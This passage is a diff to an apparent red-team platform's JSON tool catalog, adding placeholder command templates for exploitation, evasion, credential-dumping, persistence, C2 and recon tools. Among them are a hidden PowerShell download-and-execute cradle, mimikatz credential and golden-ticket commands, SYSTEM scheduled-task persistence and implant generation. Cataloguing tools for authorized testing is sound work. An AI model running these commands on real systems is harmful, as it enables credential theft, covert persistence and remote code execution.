@@ -1,6 +1,6 @@
 {
-  "version": "2026.12.11-3",
-  "_comment": "ARTEX 军火库目录：能力资源索引 + 能力链模板。只登记元数据（上游地址、许可、噪声、授权档位、集成方式），不承载可执行载荷。excluded 段显式记录本目录不收录的类别及替代路径；guard 以 tier/gate 为准做作用域与审批判定。",
+  "version": "2026.12.11-4",
+  "_comment": "ARTEX 军火库目录：能力资源索引 + 能力链模板 + 命令模板（usage）。只登记元数据（上游地址、许可、噪声、授权档位、集成方式、带 {{占位符}} 的命令），不承载可执行载荷；runbook 层按能力链渲染成操作手册。excluded 段显式记录本目录不收录的类别及替代路径；guard 以 tier/gate 为准做作用域与审批判定。",
   "policy": {
     "gates": {
       "none": "无需额外审批；仍受任务作用域约束。",
@@ -151,7 +151,10 @@
         "kind": "external",
         "ref": "msfconsole"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "msfconsole -q -x \"use {{module}}; set RHOSTS {{target}}; set RPORT {{rport}}; run\""
+      ]
     },
     {
       "id": "nuclei",
@@ -169,7 +172,10 @@
         "kind": "skill",
         "ref": "nuclei-scan"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "nuclei -u {{url}} -severity critical,high -o {{out}}/nuclei.txt"
+      ]
     },
     {
       "id": "ysoserial",
@@ -187,7 +193,10 @@
         "kind": "external",
         "ref": "java -jar ysoserial.jar"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "java -jar ysoserial.jar {{gadget}} \"{{cmd}}\" | base64 -w0"
+      ]
     },
     {
       "id": "ysoserial-dotnet",
@@ -205,7 +214,10 @@
         "kind": "external",
         "ref": "ysoserial.exe"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "ysoserial.exe -f {{formatter}} -g {{gadget}} -c \"{{cmd}}\" -o {{out}}/payload.bin"
+      ]
     },
     {
       "id": "phpggc",
@@ -223,7 +235,10 @@
         "kind": "external",
         "ref": "phpggc"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "phpggc {{chain}} system \"{{cmd}}\" -b"
+      ]
     },
     {
       "id": "marshalsec",
@@ -241,7 +256,10 @@
         "kind": "external",
         "ref": "marshalsec"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "java -cp marshalsec.jar marshalsec.jndi.LDAPRefServer \"http://{{lhost}}:1389/#{{class}}\""
+      ]
     },
     {
       "id": "jndiexploit",
@@ -259,7 +277,10 @@
         "kind": "external",
         "ref": "JNDIExploit"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "java -jar JNDIExploit.jar -i {{lhost}}"
+      ]
     },
     {
       "id": "sqlmap",
@@ -277,7 +298,10 @@
         "kind": "external",
         "ref": "sqlmap"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "sqlmap -u \"{{url}}\" --batch --level 3 --risk 2 --dbs"
+      ]
     },
     {
       "id": "exploitdb",
@@ -294,7 +318,10 @@
       "integration": {
         "kind": "external",
         "ref": "searchsploit"
-      }
+      },
+      "usage": [
+        "searchsploit {{keyword}}"
+      ]
     },
     {
       "id": "poc-in-github",
@@ -328,7 +355,10 @@
       "integration": {
         "kind": "external",
         "ref": "docs"
-      }
+      },
+      "usage": [
+        "git clone https://github.com/swisskyrepo/PayloadsAllTheThings {{out}}/PayloadsAllTheThings"
+      ]
     },
     {
       "id": "godzilla",
@@ -471,7 +501,10 @@
         "kind": "external",
         "ref": "Invoke-AmsiBypass"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "powershell -w hidden -c \"IEX (New-Object Net.WebClient).DownloadString('http://{{lhost}}/{{file}}')\""
+      ]
     },
     {
       "id": "garble",
@@ -489,7 +522,10 @@
         "kind": "external",
         "ref": "garble build"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "garble -literals -tiny build -o {{out}}/{{bin}} ./cmd/{{pkg}}"
+      ]
     },
     {
       "id": "upx",
@@ -507,7 +543,10 @@
         "kind": "external",
         "ref": "upx -9"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "upx --best --lzma -o {{out}}/{{bin}} {{bin}}"
+      ]
     },
     {
       "id": "confuserex",
@@ -525,7 +564,10 @@
         "kind": "external",
         "ref": "Confuser.CLI"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "Confuser.CLI.exe {{project}}.crproj"
+      ]
     },
     {
       "id": "ollvm",
@@ -543,7 +585,10 @@
         "kind": "external",
         "ref": "-mllvm -fla"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "clang -mllvm -fla -mllvm -sub -mllvm -bcf {{src}} -o {{out}}/{{bin}}"
+      ]
     },
     {
       "id": "syswhispers2",
@@ -561,7 +606,10 @@
         "kind": "external",
         "ref": "SysWhispers.py"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "python3 syswhispers.py --preset {{preset}} -o {{out}}/syscalls"
+      ]
     },
     {
       "id": "hellsgate",
@@ -668,7 +716,10 @@
         "kind": "external",
         "ref": "donut.exe"
       },
-      "risk": "critical"
+      "risk": "critical",
+      "usage": [
+        "donut -i {{bin}} -a 2 -o {{out}}/payload.bin"
+      ]
     },
     {
       "id": "srdi",
@@ -686,7 +737,10 @@
         "kind": "external",
         "ref": "ConvertToShellcode.py"
       },
-      "risk": "critical"
+      "risk": "critical",
+      "usage": [
+        "srdi -i {{bin}} -o {{out}}/payload.bin"
+      ]
     },
     {
       "id": "pe-sieve",
@@ -703,7 +757,10 @@
       "integration": {
         "kind": "external",
         "ref": "pe-sieve.exe"
-      }
+      },
+      "usage": [
+        "pe-sieve64.exe /pid {{pid}} /out {{out}}"
+      ]
     },
     {
       "id": "hollows-hunter",
@@ -737,7 +794,10 @@
       "integration": {
         "kind": "external",
         "ref": "capa -r rules/"
-      }
+      },
+      "usage": [
+        "capa -vv {{bin}}"
+      ]
     },
     {
       "id": "yara",
@@ -754,7 +814,10 @@
       "integration": {
         "kind": "external",
         "ref": "yara rules.yar sample"
-      }
+      },
+      "usage": [
+        "yara -r {{rules}} {{path}}"
+      ]
     },
     {
       "id": "capev2",
@@ -772,7 +835,10 @@
         "kind": "external",
         "ref": "CAPE sandbox"
       },
-      "risk": "low"
+      "risk": "low",
+      "usage": [
+        "./cape2.sh {{mode}}"
+      ]
     },
     {
       "id": "ghidra",
@@ -823,7 +889,10 @@
       "integration": {
         "kind": "external",
         "ref": "floss sample.exe"
-      }
+      },
+      "usage": [
+        "floss {{bin}}"
+      ]
     },
     {
       "id": "malwarebazaar",
@@ -892,7 +961,10 @@
         "kind": "binary",
         "ref": "mimikatz"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "mimikatz.exe \"privilege::debug\" \"sekurlsa::logonpasswords\" \"exit\""
+      ]
     },
     {
       "id": "impacket",
@@ -910,7 +982,10 @@
         "kind": "binary",
         "ref": "impacket"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "impacket-secretsdump {{domain}}/{{user}}:{{password}}@{{target}} -just-dc-ntlm"
+      ]
     },
     {
       "id": "pypykatz",
@@ -928,7 +1003,10 @@
         "kind": "binary",
         "ref": "pypykatz"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "pypykatz lsa minidump {{dump}}"
+      ]
     },
     {
       "id": "lazagne",
@@ -946,7 +1024,10 @@
         "kind": "binary",
         "ref": "laZagne"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "laZagne.exe all"
+      ]
     },
     {
       "id": "nxc",
@@ -964,7 +1045,10 @@
         "kind": "binary",
         "ref": "nxc"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "nxc smb {{target}} -u {{user}} -p {{password}} --sam"
+      ]
     },
     {
       "id": "peass",
@@ -982,7 +1066,10 @@
         "kind": "binary",
         "ref": "peass"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "./linpeas.sh -a"
+      ]
     },
     {
       "id": "hashcat",
@@ -999,7 +1086,10 @@
       "integration": {
         "kind": "external",
         "ref": "hashcat -m 1000"
-      }
+      },
+      "usage": [
+        "hashcat -m {{mode}} {{hashfile}} {{wordlist}} -r rules/best64.rule"
+      ]
     },
     {
       "id": "john",
@@ -1016,7 +1106,10 @@
       "integration": {
         "kind": "external",
         "ref": "john --wordlist"
-      }
+      },
+      "usage": [
+        "john --wordlist={{wordlist}} {{hashfile}}"
+      ]
     },
     {
       "id": "rubeus",
@@ -1034,7 +1127,10 @@
         "kind": "external",
         "ref": "Rubeus.exe"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "Rubeus.exe kerberoast /outfile:{{out}}/tgs.txt"
+      ]
     },
     {
       "id": "bloodhound",
@@ -1052,7 +1148,10 @@
         "kind": "external",
         "ref": "bloodhound-python"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "bloodhound-python -u {{user}} -p {{password}} -d {{domain}} -ns {{dc}} -c All --zip"
+      ]
     },
     {
       "id": "certipy",
@@ -1070,7 +1169,10 @@
         "kind": "external",
         "ref": "certipy find"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "certipy-ad find -u {{user}}@{{domain}} -p {{password}} -dc-ip {{dc}} -vulnerable -stdout"
+      ]
     },
     {
       "id": "donpapi",
@@ -1088,7 +1190,10 @@
         "kind": "external",
         "ref": "DonPAPI.py"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "donpapi collect -u {{user}} -p {{password}} -d {{domain}} --dc-ip {{dc}}"
+      ]
     },
     {
       "id": "sharpweb",
@@ -1106,7 +1211,10 @@
         "kind": "external",
         "ref": "SharpWeb.exe"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "SharpWeb.exe all"
+      ]
     },
     {
       "id": "mimipenguin",
@@ -1124,7 +1232,10 @@
         "kind": "external",
         "ref": "mimipenguin.sh"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "python3 mimipenguin.py"
+      ]
     },
     {
       "id": "credential-attack",
@@ -1178,7 +1289,10 @@
         "kind": "external",
         "ref": "Import-Module Persistence"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "powershell -c \"Import-Module .\\Persistence.ps1; Install-Persistence\""
+      ]
     },
     {
       "id": "empire",
@@ -1196,7 +1310,10 @@
         "kind": "external",
         "ref": "empire"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "./empire --rest --username {{user}} --password {{password}}"
+      ]
     },
     {
       "id": "persistencesniper",
@@ -1213,7 +1330,10 @@
       "integration": {
         "kind": "external",
         "ref": "Find-AllPersistence"
-      }
+      },
+      "usage": [
+        "Persistencesniper.exe /triage"
+      ]
     },
     {
       "id": "artex-session",
@@ -1248,7 +1368,10 @@
         "kind": "manual",
         "ref": "docs/ARSENAL.md#schtasks"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "schtasks /create /tn \"{{task}}\" /tr \"{{cmd}}\" /sc onlogon /ru SYSTEM /rl HIGHEST /f"
+      ]
     },
     {
       "id": "systemd-timer",
@@ -1266,7 +1389,10 @@
         "kind": "manual",
         "ref": "docs/ARSENAL.md#systemd"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "systemctl enable --now {{unit}}.timer"
+      ]
     },
     {
       "id": "wmi-subscription",
@@ -1302,7 +1428,10 @@
         "kind": "manual",
         "ref": "docs/ARSENAL.md#sshkey"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "echo \"{{pubkey}}\" >> ~/.ssh/authorized_keys"
+      ]
     },
     {
       "id": "dsrm-backdoor",
@@ -1338,7 +1467,10 @@
         "kind": "manual",
         "ref": "docs/ARSENAL.md#golden"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "mimikatz.exe \"kerberos::golden /user:{{user}} /domain:{{domain}} /sid:{{sid}} /krbtgt:{{krbtgt}} /ptt\" \"exit\""
+      ]
     },
     {
       "id": "sliver",
@@ -1356,7 +1488,11 @@
         "kind": "external",
         "ref": "sliver-server"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "sliver-server",
+        "generate --mtls {{lhost}}:8888 --os windows --save {{out}}/"
+      ]
     },
     {
       "id": "havoc",
@@ -1374,7 +1510,10 @@
         "kind": "external",
         "ref": "havoc"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "./havoc server --profile {{profile}}"
+      ]
     },
     {
       "id": "mythic",
@@ -1392,7 +1531,10 @@
         "kind": "external",
         "ref": "mythic-cli"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "sudo ./mythic-cli start"
+      ]
     },
     {
       "id": "covenant",
@@ -1428,7 +1570,10 @@
         "kind": "external",
         "ref": "teamserver"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "./teamserver {{lhost}} {{password}} {{profile}}"
+      ]
     },
     {
       "id": "brute-ratel",
@@ -1464,7 +1609,10 @@
         "kind": "binary",
         "ref": "penelope"
       },
-      "risk": "high"
+      "risk": "high",
+      "usage": [
+        "penelope -p {{lport}}"
+      ]
     },
     {
       "id": "artex-c2",
@@ -1500,7 +1648,10 @@
         "kind": "builtin",
         "ref": "server/reverse.go"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "nc -lvnp {{lport}}"
+      ]
     },
     {
       "id": "c2-supershell",
@@ -1535,7 +1686,10 @@
         "kind": "binary",
         "ref": "frps"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "frpc -c frpc.ini"
+      ]
     },
     {
       "id": "chisel",
@@ -1553,7 +1707,10 @@
         "kind": "binary",
         "ref": "chisel"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "chisel client https://{{lhost}}:{{lport}} R:socks"
+      ]
     },
     {
       "id": "suo5",
@@ -1571,7 +1728,10 @@
         "kind": "binary",
         "ref": "suo5"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "./suo5 -c {{url}} -l 1080 --socks5"
+      ]
     },
     {
       "id": "redirector-nginx",
@@ -1623,7 +1783,10 @@
         "kind": "external",
         "ref": "bbot -t"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "bbot -t {{target}} -p {{preset}}"
+      ]
     },
     {
       "id": "osmedeus",
@@ -1641,7 +1804,10 @@
         "kind": "external",
         "ref": "osmedeus scan"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "./osmedeus scan -f {{flow}} -t {{target}}"
+      ]
     },
     {
       "id": "reconftw",
@@ -1659,7 +1825,10 @@
         "kind": "external",
         "ref": "./reconftw.sh"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "./reconftw.sh -d {{domain}} -a"
+      ]
     },
     {
       "id": "caldera",
@@ -1677,7 +1846,10 @@
         "kind": "external",
         "ref": "caldera"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "python3 server.py --insecure --build"
+      ]
     },
     {
       "id": "atomic-red-team",
@@ -1695,7 +1867,10 @@
         "kind": "external",
         "ref": "Invoke-AtomicTest"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "Invoke-AtomicTest {{technique}}"
+      ]
     },
     {
       "id": "nuclei-scan",
@@ -1749,7 +1924,10 @@
         "kind": "binary",
         "ref": "gogo"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "gogo -i {{cidr}} -p {{ports}} -o {{out}}/gogo.txt"
+      ]
     },
     {
       "id": "fscan",
@@ -1767,7 +1945,10 @@
         "kind": "binary",
         "ref": "fscan"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "fscan -h {{cidr}} -p {{ports}} -o {{out}}/fscan.txt"
+      ]
     },
     {
       "id": "naabu",
@@ -1785,7 +1966,10 @@
         "kind": "binary",
         "ref": "naabu"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "naabu -host {{target}} -top-ports 1000 -o {{out}}/ports.txt"
+      ]
     },
     {
       "id": "httpx",
@@ -1803,7 +1987,10 @@
         "kind": "binary",
         "ref": "httpx"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "httpx -l {{hosts}} -title -tech-detect -status-code -o {{out}}/http.txt"
+      ]
     },
     {
       "id": "katana",
@@ -1821,7 +2008,10 @@
         "kind": "binary",
         "ref": "katana"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "katana -u {{url}} -jc -d 3 -o {{out}}/urls.txt"
+      ]
     },
     {
       "id": "oneforall",
@@ -1839,7 +2029,10 @@
         "kind": "binary",
         "ref": "oneforall"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "python3 oneforall.py --target {{domain}} run"
+      ]
     },
     {
       "id": "dirsearch",
@@ -1857,7 +2050,10 @@
         "kind": "binary",
         "ref": "dirsearch"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "dirsearch -u {{url}} -e php,asp,aspx,jsp -x 404"
+      ]
     },
     {
       "id": "gospider",
@@ -1875,7 +2071,10 @@
         "kind": "binary",
         "ref": "gospider"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "gospider -s {{url}} -d 2 -o {{out}}/gospider"
+      ]
     },
     {
       "id": "wordlists",
@@ -1960,7 +2159,10 @@
       "integration": {
         "kind": "external",
         "ref": "proxychains4"
-      }
+      },
+      "usage": [
+        "proxychains4 -f {{config}} {{cmd}}"
+      ]
     },
     {
       "id": "tor",
@@ -1977,7 +2179,10 @@
       "integration": {
         "kind": "external",
         "ref": "tor"
-      }
+      },
+      "usage": [
+        "tor -f {{torrc}}"
+      ]
     },
     {
       "id": "gost",
@@ -1994,7 +2199,10 @@
       "integration": {
         "kind": "external",
         "ref": "gost -L"
-      }
+      },
+      "usage": [
+        "gost -L socks5://:1080 -F {{upstream}}"
+      ]
     },
     {
       "id": "ligolo-proxy",
@@ -2012,7 +2220,10 @@
         "kind": "binary",
         "ref": "ligolo-proxy"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "./ligolo-proxy -selfcert -laddr {{lhost}}:11601"
+      ]
     },
     {
       "id": "ligolo-agent",
@@ -2030,7 +2241,10 @@
         "kind": "binary",
         "ref": "ligolo-agent"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "./agent -connect {{lhost}}:11601 -ignore-cert"
+      ]
     },
     {
       "id": "malleable-c2",
@@ -2118,7 +2332,10 @@
         "kind": "external",
         "ref": "iodine"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "iodine -f -P {{password}} {{domain}}"
+      ]
     },
     {
       "id": "cdn-front",
@@ -2169,7 +2386,10 @@
       "integration": {
         "kind": "external",
         "ref": "GET /breachedaccount"
-      }
+      },
+      "usage": [
+        "curl -s -H \"hibp-api-key: {{key}}\" \"https://haveibeenpwned.com/api/v3/breachedaccount/{{email}}\""
+      ]
     },
     {
       "id": "dehashed",
@@ -2186,7 +2406,10 @@
       "integration": {
         "kind": "external",
         "ref": "API"
-      }
+      },
+      "usage": [
+        "curl -s -u {{user}}:{{key}} \"https://api.dehashed.com/search?query={{email}}\""
+      ]
     },
     {
       "id": "intelx",
@@ -2220,7 +2443,10 @@
       "integration": {
         "kind": "external",
         "ref": "h8mail -t"
-      }
+      },
+      "usage": [
+        "h8mail -t {{email}} -c {{config}}"
+      ]
     },
     {
       "id": "trufflehog",
@@ -2237,7 +2463,10 @@
       "integration": {
         "kind": "external",
         "ref": "trufflehog git"
-      }
+      },
+      "usage": [
+        "trufflehog github --org={{org}} --json"
+      ]
     },
     {
       "id": "gitleaks",
@@ -2254,7 +2483,10 @@
       "integration": {
         "kind": "external",
         "ref": "gitleaks detect"
-      }
+      },
+      "usage": [
+        "gitleaks detect --source {{repo}} --report-format json --report-path {{out}}/leaks.json"
+      ]
     },
     {
       "id": "nuclei-exposures",
@@ -2272,7 +2504,10 @@
         "kind": "external",
         "ref": "-tags exposure"
       },
-      "risk": "medium"
+      "risk": "medium",
+      "usage": [
+        "nuclei -u {{url}} -tags exposure,config -o {{out}}/exposure.txt"
+      ]
     },
     {
       "id": "scan-sensitive",
@@ -2289,7 +2524,10 @@
       "integration": {
         "kind": "builtin",
         "ref": "tools/scan_sensitive.py"
-      }
+      },
+      "usage": [
+        "python3 tools/scan_sensitive.py {{path}}"
+      ]
     },
     {
       "id": "desensitize",
@@ -2306,7 +2544,10 @@
       "integration": {
         "kind": "builtin",
         "ref": "tools/desensitize.py"
-      }
+      },
+      "usage": [
+        "python3 tools/desensitize.py {{file}} -o {{out}}/masked"
+      ]
     },
     {
       "id": "breach-policy",
@@ -2357,7 +2598,10 @@
       "integration": {
         "kind": "external",
         "ref": "restic check"
-      }
+      },
+      "usage": [
+        "restic -r {{repo}} backup {{path}}"
+      ]
     },
     {
       "id": "velero",
@@ -2374,7 +2618,10 @@
       "integration": {
         "kind": "external",
         "ref": "velero backup"
-      }
+      },
+      "usage": [
+        "velero backup create {{name}} --include-namespaces {{ns}}"
+      ]
     },
     {
       "id": "chaos-mesh",
@@ -2391,7 +2638,10 @@
       "integration": {
         "kind": "external",
         "ref": "chaos-mesh"
-      }
+      },
+      "usage": [
+        "kubectl apply -f {{yaml}}"
+      ]
     },
     {
       "id": "aws-fis",
@@ -2408,7 +2658,10 @@
       "integration": {
         "kind": "external",
         "ref": "create-experiment"
-      }
+      },
+      "usage": [
+        "aws fis start-experiment --experiment-template-id {{template}}"
+      ]
     },
     {
       "id": "litmus",
@@ -2494,7 +2747,790 @@
         "kind": "builtin",
         "ref": "impact/impact.go"
       },
-      "risk": "critical"
+      "risk": "critical",
+      "usage": [
+        "artex impact drill --root {{root}} --files 500 --destroy 0.3 --seed 42"
+      ]
+    },
+    {
+      "id": "pocsuite3",
+      "name": "pocsuite3",
+      "category": "exploit",
+      "subcategory": "PoC 框架",
+      "summary": "可插拔 PoC 框架：批量验证与自定义脚本",
+      "upstream": "https://github.com/knownsec/pocsuite3",
+      "license": "Apache-2.0",
+      "side": "target",
+      "platform": "any",
+      "noise": 3,
+      "tier": "roe",
+      "risk": "medium",
+      "integration": {
+        "kind": "external",
+        "ref": "pipx install pocsuite3"
+      },
+      "usage": [
+        "pocsuite -r {{poc}} -u {{url}} --verify"
+      ],
+      "attck": [
+        "T1190"
+      ]
+    },
+    {
+      "id": "afrog",
+      "name": "afrog",
+      "category": "exploit",
+      "subcategory": "漏洞扫描",
+      "summary": "基于指纹的 PoC 批量扫描，输出 HTML 报告",
+      "upstream": "https://github.com/zan8in/afrog",
+      "license": "MIT",
+      "side": "target",
+      "platform": "cross",
+      "noise": 3,
+      "tier": "roe",
+      "risk": "medium",
+      "integration": {
+        "kind": "external",
+        "ref": "afrog"
+      },
+      "usage": [
+        "afrog -t {{url}} -o {{out}}/afrog.html"
+      ],
+      "attck": [
+        "T1190"
+      ]
+    },
+    {
+      "id": "xray",
+      "name": "xray",
+      "category": "exploit",
+      "subcategory": "综合扫描",
+      "summary": "爬虫 + 主动扫描的 Web 漏洞验证（社区版）",
+      "upstream": "https://github.com/chaitin/xray",
+      "license": "unknown",
+      "side": "target",
+      "platform": "cross",
+      "noise": 4,
+      "tier": "roe",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "./xray"
+      },
+      "usage": [
+        "xray webscan --basic-crawler {{url}} --html-output {{out}}/xray.html"
+      ],
+      "attck": [
+        "T1190"
+      ]
+    },
+    {
+      "id": "inceptor",
+      "name": "Inceptor",
+      "category": "evasion",
+      "subcategory": "载荷模板",
+      "summary": "把任意 PE 套进预编译模板生成加载器，改特征不改行为",
+      "upstream": "https://github.com/C-Sto/Inceptor",
+      "license": "unknown",
+      "side": "operator",
+      "platform": "windows",
+      "noise": 2,
+      "tier": "roe",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "Inceptor.exe"
+      },
+      "usage": [
+        "Inceptor.exe -t {{template}} -o {{out}}/loader.exe"
+      ],
+      "attck": [
+        "T1027.009"
+      ]
+    },
+    {
+      "id": "nimcrypt2",
+      "name": "Nimcrypt2",
+      "category": "evasion",
+      "subcategory": "PE 打包",
+      "summary": "Nim 实现的 PE 打包/加密，绕过静态签名",
+      "upstream": "https://github.com/icyguider/Nimcrypt2",
+      "license": "unknown",
+      "side": "operator",
+      "platform": "windows",
+      "noise": 2,
+      "tier": "roe",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "nimcrypt2"
+      },
+      "usage": [
+        "nimcrypt2 -i {{bin}} -o {{out}}/packed.exe"
+      ],
+      "attck": [
+        "T1027.002"
+      ]
+    },
+    {
+      "id": "sgn",
+      "name": "Shikata ga nai (sgn)",
+      "category": "evasion",
+      "subcategory": "编码器",
+      "summary": "多态编码器，改变 shellcode 字节分布",
+      "upstream": "https://github.com/EgeBalci/sgn",
+      "license": "MIT",
+      "side": "operator",
+      "platform": "cross",
+      "noise": 2,
+      "tier": "roe",
+      "risk": "medium",
+      "integration": {
+        "kind": "external",
+        "ref": "sgn"
+      },
+      "usage": [
+        "sgn -a 64 {{raw}} -o {{out}}/encoded.bin"
+      ],
+      "attck": [
+        "T1027.013"
+      ]
+    },
+    {
+      "id": "ekko",
+      "name": "Ekko",
+      "category": "evasion",
+      "subcategory": "睡眠混淆",
+      "summary": "Beacon 睡眠期内存加密（RtlCreateTimer 链）",
+      "upstream": "https://github.com/C-Sto/Ekko",
+      "license": "unknown",
+      "side": "operator",
+      "platform": "windows",
+      "noise": 1,
+      "tier": "lab",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "Ekko"
+      },
+      "attck": [
+        "T1027.009"
+      ],
+      "notes": "代码级模板：按 Ekko 的 timer 链改造 loader，不提供成品二进制。"
+    },
+    {
+      "id": "nanodump",
+      "name": "nanodump",
+      "category": "credential",
+      "subcategory": "LSASS 转储",
+      "summary": "低检测面的 LSASS 转储（fork、间接 syscall、PPL 绕过）",
+      "upstream": "https://github.com/fortra/nanodump",
+      "license": "BSD-3-Clause",
+      "side": "target",
+      "platform": "windows",
+      "noise": 3,
+      "tier": "roe",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "nanodump"
+      },
+      "usage": [
+        "nanodump.x64.exe --write {{out}}/lsass.dmp --fork"
+      ],
+      "attck": [
+        "T1003.001"
+      ]
+    },
+    {
+      "id": "lsassy",
+      "name": "lsassy",
+      "category": "credential",
+      "subcategory": "远程 LSASS",
+      "summary": "远程读取 LSASS 并解析凭据，无需落地工具",
+      "upstream": "https://github.com/Hackndo/lsassy",
+      "license": "MIT",
+      "side": "target",
+      "platform": "cross",
+      "noise": 3,
+      "tier": "roe",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "lsassy"
+      },
+      "usage": [
+        "lsassy -u {{user}} -p {{password}} -d {{domain}} {{target}}"
+      ],
+      "attck": [
+        "T1003.001"
+      ]
+    },
+    {
+      "id": "sharpdpapi",
+      "name": "SharpDPAPI",
+      "category": "credential",
+      "subcategory": "DPAPI",
+      "summary": "机器/用户 DPAPI 解密：凭据、浏览器、计划任务",
+      "upstream": "https://github.com/GhostPack/SharpDPAPI",
+      "license": "BSD-3-Clause",
+      "side": "target",
+      "platform": "windows",
+      "noise": 2,
+      "tier": "roe",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "SharpDPAPI.exe"
+      },
+      "usage": [
+        "SharpDPAPI.exe machinetriage"
+      ],
+      "attck": [
+        "T1555"
+      ]
+    },
+    {
+      "id": "cloudfox",
+      "name": "CloudFox",
+      "category": "credential",
+      "subcategory": "云权限枚举",
+      "summary": "按云凭据枚举可读资源与提权路径（AWS/Azure/GCP）",
+      "upstream": "https://github.com/BishopFox/cloudfox",
+      "license": "MIT",
+      "side": "operator",
+      "platform": "any",
+      "noise": 1,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "external",
+        "ref": "cloudfox"
+      },
+      "usage": [
+        "cloudfox aws --profile {{profile}} all-checks"
+      ],
+      "attck": [
+        "T1526"
+      ]
+    },
+    {
+      "id": "aws-cli",
+      "name": "AWS CLI",
+      "category": "credential",
+      "subcategory": "云 API 客户端",
+      "summary": "作为云凭据验证与资源枚举的底座",
+      "upstream": "https://github.com/aws/aws-cli",
+      "license": "Apache-2.0",
+      "side": "operator",
+      "platform": "any",
+      "noise": 0,
+      "tier": "open",
+      "risk": "low",
+      "integration": {
+        "kind": "external",
+        "ref": "aws"
+      },
+      "usage": [
+        "aws sts get-caller-identity --profile {{profile}}",
+        "aws s3 ls --profile {{profile}}"
+      ],
+      "attck": [
+        "T1526"
+      ]
+    },
+    {
+      "id": "adaptixc2",
+      "name": "AdaptixC2",
+      "category": "c2",
+      "subcategory": "C2 框架",
+      "summary": "现代 C2：多 listener、多 profile、REST API",
+      "upstream": "https://github.com/Adaptix-Framework/AdaptixC2",
+      "license": "GPL-3.0",
+      "side": "both",
+      "platform": "cross",
+      "noise": 4,
+      "tier": "roe",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "./teamserver"
+      },
+      "usage": [
+        "./teamserver {{lhost}} {{password}}"
+      ],
+      "attck": [
+        "T1071"
+      ]
+    },
+    {
+      "id": "merlin",
+      "name": "Merlin",
+      "category": "c2",
+      "subcategory": "C2 框架",
+      "summary": "HTTP/2 gRPC 通信的跨平台 C2",
+      "upstream": "https://github.com/Ne0nd0g/merlin",
+      "license": "BSD-3-Clause",
+      "side": "both",
+      "platform": "cross",
+      "noise": 4,
+      "tier": "roe",
+      "risk": "high",
+      "integration": {
+        "kind": "external",
+        "ref": "./merlin-server"
+      },
+      "attck": [
+        "T1071.001"
+      ]
+    },
